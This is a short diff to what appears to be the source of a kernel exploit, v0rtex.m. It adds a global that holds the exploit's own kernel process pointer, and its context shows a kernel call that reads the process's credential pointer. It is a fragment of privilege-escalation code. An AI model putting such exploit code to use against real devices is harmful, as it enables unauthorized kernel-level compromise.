@@ -1,0 +1,21 @@
+--- a/src/v0rtex.m	2026-11-20 00:24:00
++++ b/src/v0rtex.m	2026-11-20 00:24:00
+@@ -50,6 +50,10 @@
+ #include "offsets.h"
+ #include "v0rtex.h"
+ 
++/* Set while the exploit runs; lets callbacks walk our proc without another
++   kernel task/port translation. */
++kptr_t g_v0_self_proc = 0;
++
+ // ********** ********** ********** get rid of ********** ********** **********
+ 
+ #ifdef __LP64__
+@@ -1528,6 +1532,7 @@
+     {
+         goto out;
+     }
++    g_v0_self_proc = self_proc;
+ 
+     kptr_t self_ucred = 0;
+     r = KCALL(OFF(copyout), self_proc + off->proc_ucred, &self_ucred, sizeof(self_ucred), 0, 0, 0, 0);
